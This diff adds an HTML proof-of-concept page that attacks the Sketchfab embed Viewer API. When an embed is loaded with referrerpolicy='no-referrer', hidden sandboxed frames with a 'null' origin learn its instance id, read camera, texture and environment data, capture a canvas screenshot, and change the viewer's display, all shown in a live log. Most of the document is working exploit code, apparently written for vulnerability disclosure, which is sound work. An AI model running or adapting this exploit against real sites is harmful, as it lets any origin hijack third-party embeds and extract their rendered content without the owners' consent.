@@ -1,0 +1,170 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>f5904 PoC — Sketchfab no-referrer embed Viewer API accepts any origin (opaque-origin attacker frame)</title>
+<style>
+  body { font-family: sans-serif; margin: 12px; }
+  .row { display: flex; gap: 16px; flex-wrap: wrap; }
+  .col { flex: 1 1 380px; }
+  iframe { border: 2px solid #888; background: #eee; }
+  iframe.victim { border-color: #c00; }
+  iframe.control { border-color: #06c; }
+  pre { background: #111; color: #0f0; padding: 8px; height: 330px; overflow: auto; font-size: 11px; white-space: pre-wrap; }
+  #shot { width: 420px; height: 300px; object-fit: contain; background: #000; }
+  #counts { font-size: 16px; font-weight: bold; }
+</style>
+<h1>Sketchfab embed: <code>referrerpolicy="no-referrer"</code> makes the Viewer API accept commands from any origin</h1>
+<p>
+Left is the VICTIM embed, loaded with <b>referrerpolicy="no-referrer"</b>, so its <code>document.referrer</code> is the empty
+string and the Viewer API sets its trusted parent domain to <code>"*"</code>.
+Right is the CONTROL embed with the default referrer policy (<code>document.referrer = https://tanknight.blog/...</code>).
+The attacker is a sandboxed <code>srcdoc</code> frame (opaque origin <code>"null"</code>) on this page. It does not know the
+embed's <code>api_id</code>: it sends <code>api.initialize</code> with a guessed id and the embed replies with its real one.
+</p>
+<div class="row">
+  <div class="col">
+    <h2>VICTIM embed &mdash; iframe referrerpolicy="no-referrer" (api_id=f5904v)</h2>
+    <iframe id="victim" class="victim" referrerpolicy="no-referrer" width="420" height="300"
+      src="https://sketchfab.com/models/e3c3072cab4b4ef2ba8bc796f588d1ef/embed?api_version=1.12.1&amp;api_id=f5904v&amp;autostart=1"></iframe>
+  </div>
+  <div class="col">
+    <h2>CONTROL embed &mdash; default referrer (api_id=ctl5904)</h2>
+    <iframe id="control" class="control" width="420" height="300"
+      src="https://sketchfab.com/models/e3c3072cab4b4ef2ba8bc796f588d1ef/embed?api_version=1.12.1&amp;api_id=ctl5904&amp;autostart=1"></iframe>
+  </div>
+</div>
+<p id="counts">responses received by the opaque-origin attacker frames: victim=0, control=0</p>
+<div class="row">
+  <div class="col">
+    <h2>Canvas JPEG returned to the attacker frame by <code>getScreenShot</code></h2>
+    <img id="shot" alt="(waiting for getScreenShot result)">
+  </div>
+  <div class="col">
+    <h2>Live log</h2>
+    <pre id="log"></pre>
+  </div>
+</div>
+<script>
+var logEl = document.getElementById('log');
+var countsEl = document.getElementById('counts');
+var shotEl = document.getElementById('shot');
+var victimGot = 0, controlGot = 0, t0 = Date.now(), shotTries = 0;
+
+function ts() { return ((Date.now() - t0) / 1000).toFixed(1) + 's'; }
+function line(s) {
+  logEl.textContent += '[' + ts() + '] ' + s + '\n';
+  logEl.scrollTop = logEl.scrollHeight;
+}
+function cut(v, n) {
+  var s;
+  try { s = typeof v === 'string' ? v : JSON.stringify(v); } catch (e) { s = String(v); }
+  if (s === undefined) s = String(v);
+  return s.length > n ? s.slice(0, n) + '...(' + s.length + ' chars)' : s;
+}
+function updateCounts() {
+  countsEl.textContent = 'responses received by the opaque-origin attacker frames: victim=' + victimGot + ', control=' + controlGot;
+}
+
+window.addEventListener('message', function (e) {
+  var d = e.data;
+  if (!d || typeof d !== 'object' || d.relay !== 1) return;
+  var role = d.role, tag = role === 'victim' ? 'VICTIM(no-referrer)' : 'CONTROL(default-ref)';
+  if (d.ev === 'alive') {
+    line('attacker frame "' + role + '" running at origin "' + d.origin + '" -> parent.frames[' + d.target + ']');
+    return;
+  }
+  if (d.ev === 'tick') { return; }
+  if (d.ev === 'send') {
+    line('attacker(origin null) -> ' + tag + ': api.request member=' + d.member + ' args=' + cut(d.args, 70));
+    return;
+  }
+  if (d.ev === 'got') {
+    if (role === 'victim') victimGot++; else controlGot++;
+    updateCounts();
+    if (d.type === 'api.initialize.result') {
+      var members = (d.results && d.results[2]) ? d.results[2].length : 0;
+      line(tag + ': api.initialize.result from ' + d.origin + ' requestId=' + d.requestId +
+           ' results=[null,"' + (d.results && d.results[1]) + '",[' + members + ' members]]');
+      line('  -> attacker learned the real instanceId "' + (d.results && d.results[1]) + '" from the reply');
+    } else if (d.type === 'api.request.result') {
+      var rid = d.requestId || '';
+      if (rid === 'req-getScreenShot' && d.results && typeof d.results[1] === 'string' && d.results[1].indexOf('data:image') === 0) {
+        shotEl.src = d.results[1];
+        line(tag + ': api.request.result getScreenShot -> data:image/jpeg;base64,(' + (d.results[1].length) + ' chars) [rendered left]');
+      } else {
+        line(tag + ': api.request.result ' + rid + ' -> ' + cut(d.results, 170));
+      }
+      if (rid === 'req-getScreenShot' && !(d.results && typeof d.results[1] === 'string' && d.results[1].indexOf('data:image') === 0) && shotTries < 5) {
+        shotTries++;
+        setTimeout(function () {
+          parent.frames[2].postMessage({retryShot: 1}, '*');
+        }, 1500);
+      }
+    } else if (d.type === 'api.event') {
+      /* event stream subscribed by the attacker; summaries skipped to keep the log short */
+    } else if (d.type === 'api.request.result' || d.type === 'api.request.result') {
+      line(tag + ': ' + d.type + ' -> ' + cut(d.results, 150));
+    } else {
+      line(tag + ': ' + d.type + ' -> ' + cut(d.results, 150));
+    }
+  }
+}, false);
+
+function child(role, targetIdx) {
+  var seq = 0, inited = false, realId = null, ri = 0;
+  var requests = [
+    ['getFov', []],
+    ['getCameraLookAt', []],
+    ['getWireframe', []],
+    ['getShadingStyle', []],
+    ['getTextureList', []],
+    ['getEnvironment', []],
+    ['getScreenShot', []],
+    ['setWireframe', [true, {color: '#ff0000'}]],
+    ['setBackground', [{color: '#112233'}]],
+    ['lookat', [[3, 4, 5], [0, 0, 0], 0.1]],
+    ['stop', []],
+    ['start', []]
+  ];
+  function relay(o) { o.relay = 1; o.role = role; parent.postMessage(o, '*'); }
+  relay({ev: 'alive', origin: String(window.origin), target: targetIdx});
+  function sendReq(q) {
+    relay({ev: 'send', member: q[0], args: q[1]});
+    parent.frames[targetIdx].postMessage({type: 'api.request', instanceId: realId, requestId: 'req-' + q[0], member: q[0], arguments: q[1]}, '*');
+  }
+  window.addEventListener('message', function (e) {
+    var d = e.data || {};
+    if (e.origin !== 'https://sketchfab.com') return;
+    relay({ev: 'got', origin: e.origin, type: d.type, instanceId: d.instanceId, requestId: d.requestId, results: d.results});
+    if (d.type === 'api.initialize.result' && !inited) {
+      inited = true;
+      realId = (d.results && d.results[1]) || d.instanceId;
+      var iv = setInterval(function () {
+        if (ri >= requests.length) { clearInterval(iv); return; }
+        sendReq(requests[ri++]);
+      }, 300);
+    }
+  });
+  window.addEventListener('message', function (e) {
+    if (e.data && e.data.retryShot && inited) sendReq(['getScreenShot', []]);
+  });
+  setInterval(function () {
+    seq++;
+    if (!inited) {
+      parent.frames[targetIdx].postMessage({type: 'api.initialize', requestId: 'init-' + role + '-' + seq, name: '1.12.1', instanceId: 'attacker-does-not-know'}, '*');
+    }
+  }, 700);
+}
+
+function spawn(id, role, targetIdx) {
+  var f = document.createElement('iframe');
+  f.id = id; f.style.cssText = 'width:1px;height:1px;position:absolute;left:-9999px';
+  f.setAttribute('sandbox', 'allow-scripts');
+  f.srcdoc = '<body><scr' + 'ipt>(' + child.toString() + ')("' + role + '",' + targetIdx + ');</scr' + 'ipt></body>';
+  document.body.appendChild(f);
+}
+spawn('attacker-victim', 'victim', 0);
+spawn('attacker-control', 'control', 1);
+</script>
+</body>
+</html>
